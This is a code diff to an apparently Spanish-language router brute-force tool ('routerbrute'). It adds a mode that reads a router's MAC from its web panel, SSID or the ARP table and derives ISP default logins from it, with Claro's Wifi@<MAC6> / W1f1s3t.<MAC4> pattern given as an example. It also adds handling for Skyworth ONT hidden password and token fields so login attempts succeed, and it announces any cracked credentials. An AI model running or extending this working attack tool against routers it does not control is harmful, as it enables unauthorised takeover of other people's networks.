@@ -41,7 +41,9 @@ import json
 import os
 import random
 import re
+import socket
 import ssl
+import subprocess
 import sys
 import threading
 import time
@@ -401,6 +403,62 @@ def norm_mac(mac):
     return h if len(h) in (6, 12) else None
 
 
+FULL_MAC_RE = re.compile(
+    r"(?:[0-9A-Fa-f]{2}[:-]){5}[0-9A-Fa-f]{2}")
+
+
+def mac6_from(value):
+    """Normaliza una MAC (con o sin separadores) a sus últimos 6 hex."""
+    h = re.sub(r"[^0-9A-Fa-f]", "", value or "").upper()
+    return h[-6:] if len(h) >= 6 else None
+
+
+def resolve_ip(url):
+    """IP de la URL objetivo (o None si no es resoluble)."""
+    host = urllib.parse.urlparse(url or "").hostname
+    if not host:
+        return None
+    try:
+        infos = socket.getaddrinfo(host, None)
+    except OSError:
+        return host
+    for fam, _, _, _, sa in infos:
+        if fam == socket.AF_INET:
+            return sa[0]
+    return host
+
+
+def neighbor_mac(ip):
+    """MAC del vecino L2 para `ip` (tabla de vecinos/ARP del sistema)."""
+    if not ip or ip.startswith("127."):
+        return None
+    cmds = (["ip", "neigh", "show", ip], ["ip", "neighbor", "show", ip],
+            ["arp", "-n", ip])
+    for cmd in cmds:
+        try:
+            out = subprocess.run(cmd, stdout=subprocess.PIPE,
+                                 stderr=subprocess.DEVNULL, text=True,
+                                 timeout=3).stdout or ""
+        except (OSError, subprocess.SubprocessError):
+            continue
+        m = FULL_MAC_RE.search(out)
+        if m:
+            mac = re.sub(r"[^0-9A-Fa-f]", "", m.group(0)).upper()
+            if mac not in ("000000000000", "FFFFFFFFFFFF"):
+                return mac
+    try:
+        with open("/proc/net/arp", "r", errors="ignore") as fh:
+            for line in fh:
+                cols = line.split()
+                if len(cols) >= 4 and cols[0] == ip and FULL_MAC_RE.match(cols[3]):
+                    mac = re.sub(r"[^0-9A-Fa-f]", "", cols[3]).upper()
+                    if mac not in ("000000000000", "FFFFFFFFFFFF"):
+                        return mac
+    except OSError:
+        pass
+    return None
+
+
 def context_from(mac, ssid):
     ctx = {}
     h = norm_mac(mac)
@@ -490,6 +548,12 @@ def detect_operator(session, url, args):
     if not hay.strip():
         return {"error": "sin datos para identificar (ni URL ni SSID)", "url": url}
 
+    macs = []
+    for m in FULL_MAC_RE.finditer(hay):
+        mac = re.sub(r"[^0-9A-Fa-f]", "", m.group(0)).upper()
+        if mac not in macs and mac not in ("000000000000", "FFFFFFFFFFFF"):
+            macs.append(mac)
+
     scores, evidence = {}, {}
     for isp, prof in ISP_PROFILES.items():
         for pat, weight in prof.get("fingerprints", {}).items():
@@ -518,6 +582,7 @@ def detect_operator(session, url, args):
         "score": ranked[0][1] if ranked else 0,
         "ranked": ranked,
         "evidence": evidence,
+        "macs": macs,
     }
 
 
@@ -550,6 +615,96 @@ def print_operator_report(info, args):
         if sscore >= score - 5:
             print("[!] empate con %s (%d pts): revisa el panel antes de elegir"
                   % (second, sscore))
+
+
+# ---------------------- flujo automático (--auto) --------------------------
+
+def report_found(found, saved_path=None):
+    """Aviso inequívoco de credenciales válidas (banner + campana + notify)."""
+    rule = "=" * 66
+    if sys.stdout.isatty():
+        print("\a", end="", flush=True)
+    print("\n%s" % rule)
+    print("[+] CREDENCIALES VÁLIDAS ENCONTRADAS")
+    for i, f in enumerate(found, 1):
+        if len(found) > 1:
+            print("  [%d]" % i)
+        print("    Usuario    : %s" % f["user"])
+        print("    Contraseña : %s" % f["password"])
+        print("    URL        : %s" % f["url"])
+    if saved_path:
+        print("    Guardado en: %s" % saved_path)
+    print("%s" % rule, flush=True)
+    if (os.environ.get("DISPLAY") or os.environ.get("WAYLAND_DISPLAY")):
+        msg = "; ".join("%s / %s" % (f["user"], f["password"])
+                        for f in found)
+        try:
+            subprocess.run(
+                ["notify-send", "-a", "routerbrute",
+                 "Credenciales encontradas", msg],
+                stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL,
+                timeout=3)
+        except (OSError, subprocess.SubprocessError):
+            pass
+
+
+def resolve_auto_mac(args, operator):
+    """Obtiene la MAC del router y devuelve (MAC6, fuente, MAC completa).
+
+    Prioridad: --mac explícito > MAC visible en el panel (HTML/cabeceras) >
+    sufijo hex del --ssid > tabla de vecinos/ARP del sistema para la IP.
+    """
+    if args.mac:
+        h = norm_mac(args.mac)
+        if h:
+            return h[-6:], "argumento --mac", (h if len(h) == 12 else None)
+    for m in (operator or {}).get("macs") or []:
+        h = norm_mac(m)
+        if h:
+            return h[-6:], "panel", (h if len(h) == 12 else None)
+    if args.ssid:
+        runs = re.findall(r"[0-9A-Fa-f]+", args.ssid)
+        if runs and len(runs[-1]) >= 6:
+            return runs[-1][-6:].upper(), "sufijo del SSID", None
+    ip = resolve_ip(args.login_url or args.url)
+    mac = neighbor_mac(ip)
+    if mac:
+        return mac[-6:], "tabla de vecinos/ARP (%s)" % ip, mac
+    return None, None, None
+
+
+def auto_priority_pairs(args, mac6, isps):
+    """Pares (usuario, clave) derivados de la MAC, en orden de intento.
+
+    Primero el par exacto del perfil del operador (p.ej. Claro:
+    Wifi@<MAC6> / W1f1s3t.<MAC4>) y luego variantes del último dígito
+    hexadecimal de la MAC (±1, ±2, ±3) por si la MAC de la tabla ARP/WiFi no
+    es la misma que usa el operador para derivar la contraseña.
+    """
+    pairs, seen = [], set()
+
+    def add(ctx_mac6):
+        ctx = context_from(ctx_mac6, args.ssid)
+        for isp in isps:
+            prof = ISP_PROFILES.get(isp, {})
+            ut = prof.get("user_templates") or []
+            pt = prof.get("pass_templates") or []
+            if not ut or not pt:
+                continue
+            u = fill_template(ut[0], ctx)
+            p = fill_template(pt[0], ctx)
+            if u and p and (u, p) not in seen:
+                seen.add((u, p))
+                pairs.append((u, p))
+
+    add(mac6)
+    try:
+        nib = int(mac6[-1], 16)
+    except (ValueError, IndexError):
+        return pairs
+    for delta in (1, -1, 2, -2, 3, -3):
+        add(mac6[:-1] + ("%X" % ((nib + delta) % 16)))
+    return pairs
 
 
 # -------------------------- importación de CSV -----------------------------
@@ -658,15 +813,17 @@ def build_candidates(args):
         return False
 
     # CSV externos (se cargan ya para intercalarlos en orden)
+    derive_only = bool(getattr(args, "derive", False))
     csv_data = []
-    for value in (getattr(args, "csv", None) or []):
-        path = resolve_csv(value)
-        if not path:
-            raise SystemExit("[-] CSV no encontrado: %s (ruta o nombre de "
-                             "wordlists/: many-passwords, defaultcreds, "
-                             "drumworks, seclists)" % value)
-        cu, cp = read_csv(path)
-        csv_data.append([path, cu, cp, 0, 0])
+    if not derive_only:
+        for value in (getattr(args, "csv", None) or []):
+            path = resolve_csv(value)
+            if not path:
+                raise SystemExit("[-] CSV no encontrado: %s (ruta o nombre de "
+                                 "wordlists/: many-passwords, defaultcreds, "
+                                 "drumworks, seclists)" % value)
+            cu, cp = read_csv(path)
+            csv_data.append([path, cu, cp, 0, 0])
 
     # usuarios: explícitos > fichero > ISP > genéricos > CSV (los del CSV al final)
     if args.user:
@@ -687,13 +844,14 @@ def build_candidates(args):
         for t in (args.user_pattern or []):
             if "{" not in t:
                 add_u(t)
-    for isp in isps:
-        for u in ISP_USERS.get(isp, []):
+    if not derive_only:
+        for isp in isps:
+            for u in ISP_USERS.get(isp, []):
+                add_u(u)
+        for u in GENERIC_USERS:
             add_u(u)
-    for u in GENERIC_USERS:
-        add_u(u)
-    for st in csv_data:
-        st[3] = sum(1 for u in st[1] if add_u(u))
+        for st in csv_data:
+            st[3] = sum(1 for u in st[1] if add_u(u))
 
     # contraseñas: explícitas > ficheros > derivadas MAC/SSID > ISP > CSV > genéricas
     if args.password:
@@ -719,10 +877,11 @@ def build_candidates(args):
             if "{" not in t:
                 add_p(t)
 
-    # listas por ISP
-    for isp in isps:
-        for p in ISP_PASSWORDS.get(isp, []):
-            add_p(p)
+    # listas por ISP (no en modo --derive)
+    if not derive_only:
+        for isp in isps:
+            for p in ISP_PASSWORDS.get(isp, []):
+                add_p(p)
 
     # CSV importados
     for st in csv_data:
@@ -737,8 +896,9 @@ def build_candidates(args):
                   % (shown, nu, np))
 
     # genéricos
-    for p in GENERIC_PASSWORDS:
-        add_p(p)
+    if not derive_only:
+        for p in GENERIC_PASSWORDS:
+            add_p(p)
 
     return users, pws
 
@@ -802,8 +962,21 @@ def pick_fields(form, args):
     fields = form["fields"]
     uf, pf = args.user_field, args.pass_field
     if not pf:
+        # 1) input visible type=password; si el form trae hidden tipo
+        #    Password1/Password2 antes (ONTs Skyworth), se elige el real.
         for fl in fields:
-            if fl["type"] == "password" or re.search(r"pass|clave|pwd|contras", fl["name"], re.I):
+            if fl["type"] == "password":
+                pf = fl["name"]
+                break
+    if not pf:
+        for fl in fields:
+            if fl["type"] != "hidden" and \
+                    re.search(r"pass|clave|pwd|contras", fl["name"], re.I):
+                pf = fl["name"]
+                break
+    if not pf:
+        for fl in fields:
+            if re.search(r"pass|clave|pwd|contras", fl["name"], re.I):
                 pf = fl["name"]
                 break
     if not uf:
@@ -827,17 +1000,29 @@ def attempt_form(session, page_url, args, uf, pf, user, pw):
         return r0
     base = r0.url
     action = urllib.parse.urljoin(base, form["action"] or base)
+    # Algunos ONTs (p.ej. Skyworth de Claro) completan por JavaScript campos
+    # ocultos justo antes del submit: Password1/Password2 = Password y
+    # token = getCookie("TOKEN"). Si no se hace, el POST llega con Password
+    # vacío y token vacío y el panel rechaza incluso credenciales válidas.
+    cookies = {c.name.lower(): c.value for c in session.cookies}
+    fill_pw_re = re.compile(
+        r"^(?:password|passwd|pwd|pass|clave|contrasena|contraseña)\d+$", re.I)
+    token_fields = ("token", "csrf_token", "csrf", "authenticity_token", "_token")
     data = []
     for fl in form["fields"]:
-        n, t = fl["name"], fl["type"]
+        n, t, v = fl["name"], fl["type"], fl["value"] or ""
         if t in ("submit", "button", "reset", "image"):
             continue
         if n == uf:
             data.append((n, user))
         elif n == pf:
             data.append((n, pw))
+        elif not v and t == "hidden" and fill_pw_re.match(n):
+            data.append((n, pw))
+        elif not v and n.lower() in token_fields and n.lower() in cookies:
+            data.append((n, cookies[n.lower()]))
         else:
-            data.append((n, fl["value"] or ""))
+            data.append((n, v))
     for e in (args.extra_field or []):
         if "=" in e:
             k, v = e.split("=", 1)
@@ -861,7 +1046,9 @@ def looks_success(resp, baseline, args):
     if ONT_SUCCESS_RE.search(text):
         return True
 
-    if DEFAULT_FAIL_RE.search(text) and not DEFAULT_SUCCESS_RE.search(text):
+    # El fallo explícito manda aunque la página contenga palabras genéricas
+    # como "wireless" o "configuration" (evita falsos positivos).
+    if DEFAULT_FAIL_RE.search(text):
         return False
     if baseline is not None and resp.url != baseline.url and \
             not re.search(r"login|signin|error|auth|index[^/]*\.(php|html?)$", resp.url, re.I):
@@ -903,6 +1090,17 @@ def main():
     ap.add_argument("--detect", action="store_true",
                     help="solo identificar el operador (y fabricante) y salir; "
                          "no prueba credenciales")
+    ap.add_argument("--auto", action="store_true",
+                    help="flujo automático: identifica la MAC del router "
+                         "(panel/SSID/vecinos), normaliza sus últimos 6 hex, "
+                         "detecta operador y fabricante, y prueba primero las "
+                         "credenciales derivadas de esa MAC "
+                         "(p.ej. Claro: Wifi@<MAC6> / W1f1s3t.<MAC4>)")
+    ap.add_argument("--derive", "--only-derived", dest="derive", action="store_true",
+                    help="prueba SOLO las credenciales derivadas de la MAC/SSID "
+                         "(plantillas del perfil y variantes ±1..±3 de la MAC) y "
+                         "termina; no recorre listas fijas, genéricas ni CSV. "
+                         "Implica --auto")
 
     ap.add_argument("--user", action="append", help="usuario fijo (repetible)")
     ap.add_argument("--users-file", help="fichero de usuarios, uno por línea")
@@ -916,7 +1114,7 @@ def main():
     ap.add_argument("--ssid", help="SSID de la red (opcional, para patrones {SSID})")
     ap.add_argument("--user-pattern", action="append",
                     help="plantilla de usuario extra, p.ej. 'Wifi@{MAC6}'")
-    ap.add_argument("--isp", default="all",
+    ap.add_argument("--isp", default=None,
                     help="ISPs: all | auto (detecta el operador) | "
                          "tigo,une,movistar,claro,etb,wom,virgin")
     ap.add_argument("--pattern", action="append",
@@ -952,13 +1150,16 @@ def main():
     ap.add_argument("--verbose", action="store_true")
     ap.add_argument("--quiet", action="store_true")
     args = ap.parse_args()
+    if args.isp is None:
+        args.isp = "auto" if (args.auto or args.derive) else "all"
 
     if not args.url and not (args.detect or args.gen):
         raise SystemExit("[-] falta -u/--url (solo --detect/--gen pueden ir sin URL)")
 
     session = make_session(args)
     operator = None
-    if args.detect or args.isp.strip().lower() in ("auto", "detect"):
+    isp_auto = args.isp.strip().lower() in ("auto", "detect")
+    if args.detect or args.auto or args.derive or isp_auto:
         operator = detect_operator(session, args.login_url or args.url, args)
         if args.detect:
             print_operator_report(operator, args)
@@ -968,19 +1169,49 @@ def main():
                   % operator["error"], file=sys.stderr)
         else:
             print_operator_report(operator, args)
-            if operator.get("isp"):
+            if isp_auto and operator.get("isp"):
                 args.isp = operator["isp"]
+
+    auto_pairs = []
+    if args.auto or args.derive:
+        mac6, mac_src, mac_full = resolve_auto_mac(args, operator)
+        if not mac6:
+            print("[!] %s: no se pudo identificar la MAC del router "
+                  "(panel/SSID/vecinos); usa --mac o --ssid"
+                  % ("--derive" if args.derive else "--auto"), file=sys.stderr)
+        else:
+            if not args.mac:
+                args.mac = mac6
+            if not args.quiet:
+                det = ("  (MAC completa %s)" % mac_full
+                       if mac_full and len(mac_full) == 12 else "")
+                print("[*] MAC router   : %s%s  [fuente: %s]"
+                      % (mac6, det, mac_src))
+            auto_pairs = auto_priority_pairs(args, mac6, parse_isp(args.isp))
+            if auto_pairs and not args.quiet:
+                print("[*] par derivado: %s / %s%s"
+                      % (auto_pairs[0][0], auto_pairs[0][1],
+                         "  (+%d variantes MAC)" % (len(auto_pairs) - 1)
+                         if len(auto_pairs) > 1 else ""))
 
     users, pws = build_candidates(args)
 
+    uset, pset = set(users), set(pws)
+    prio_in_cart = sum(1 for (u, p) in auto_pairs if u in uset and p in pset)
+    total = len(auto_pairs) + len(users) * len(pws) - prio_in_cart
+
     if args.gen:
+        if auto_pairs:
+            print("[*] Pares derivados de la MAC (orden de intento):")
+            for u, p in auto_pairs:
+                print("   %s / %s" % (u, p))
         print("[*] Usuarios (%d):" % len(users))
         for u in users:
             print("   " + u)
         print("[*] Contraseñas (%d):" % len(pws))
         for p in pws:
             print("   " + p)
-        print("[*] Combinaciones: %d" % (len(users) * len(pws)))
+        print("[*] Combinaciones: %d" % total)
         return
 
     if not users or not pws:
@@ -1022,17 +1253,18 @@ def main():
 
     if not args.quiet:
         print("[*] objetivo : %s" % args.url)
-        print("[*] modo     : %s" % mode)
+        print("[*] modo     : %s%s"
+              % (mode, "  (solo derivadas de la MAC/SSID)" if args.derive else ""))
         if mode == "form":
             print("[*] formulario: %s %s  (campos: %s / %s)"
                   % (form_ctx["method"].upper(),
                      urllib.parse.urljoin(page_url, form_ctx["action"] or page_url),
                      uf, pf))
         print("[*] usuarios : %d | contraseñas: %d | combinaciones: %d"
-              % (len(users), len(pws), len(users) * len(pws)))
+              % (len(users), len(pws), total))
 
     if args.dry_run:
-        u, p = users[0], pws[0]
+        u, p = (auto_pairs[0] if auto_pairs else (users[0], pws[0]))
         s2 = make_session(args)
         if mode == "basic":
             r = s2.get(args.url, auth=(u, p), timeout=args.timeout, allow_redirects=True)
@@ -1040,23 +1272,36 @@ def main():
                   % (u, p, r.status_code, len(r.text), r.url))
         else:
             r = attempt_form(s2, page_url, args, uf, pf, u, p)
+            ok_dry = looks_success(r, baseline, args)
             print("[dry-run] %s/%s -> HTTP %s (%d bytes) url=%s success=%s"
                   % (u, p, r.status_code if r is not None else "?",
                      len(r.text) if r is not None else 0,
-                     r.url if r is not None else "?", looks_success(r, baseline, args)))
+                     r.url if r is not None else "?", ok_dry))
+            print("[+] DRY-RUN: credenciales VÁLIDAS -> usuario %s / contraseña %s"
+                  % (u, p) if ok_dry else
+                  "[-] DRY-RUN: credenciales no válidas -> %s / %s" % (u, p),
+                  flush=True)
             if r is not None:
                 print("[dry-run] primeras líneas:")
                 print("    " + " ".join(r.text.split())[:300])
         return
 
-    total = len(users) * len(pws)
     if args.max_attempts and total > args.max_attempts:
         total = args.max_attempts
 
     def cred_iter():
         n = 0
+        tried_prio = set()
+        for pair in auto_pairs:
+            if args.max_attempts and n >= args.max_attempts:
+                return
+            tried_prio.add(pair)
+            yield pair
+            n += 1
         for u in users:
             for p in pws:
+                if (u, p) in tried_prio:
+                    continue
                 if args.max_attempts and n >= args.max_attempts:
                     return
                 yield (u, p)
@@ -1162,7 +1407,7 @@ def main():
                 r2, ok2, code, size, url = resolve_confirm(u, p)
                 if ok2:
                     with lock:
-                        if not any(f["user"] == u and f["pass"] == p for f in found):
+                        if not any(f["user"] == u and f["password"] == p for f in found):
                             found.append({"user": u, "password": p, "url": url})
                             print("\n[+] CREDENCIALES ENCONTRADAS: %s / %s  (%s %db)"
                                   % (u, p, code, size), flush=True)
@@ -1211,15 +1456,19 @@ def main():
         "passwords_tried": len(pws),
         "found": found,
     }
+    saved = False
     try:
         with open(args.output, "w", encoding="utf-8") as fh:
             json.dump(result, fh, indent=2, ensure_ascii=False)
-        if found and not args.quiet:
+        saved = True
+        if not args.quiet:
             print("[*] resultado guardado en %s" % args.output)
     except OSError as e:
         print("[!] no se pudo guardar %s: %s" % (args.output, e), file=sys.stderr)
 
-    if not found:
+    if found:
+        report_found(found, args.output if saved else None)
+    else:
         print("[-] sin credenciales válidas en el diccionario probado")
         sys.exit(1)
 
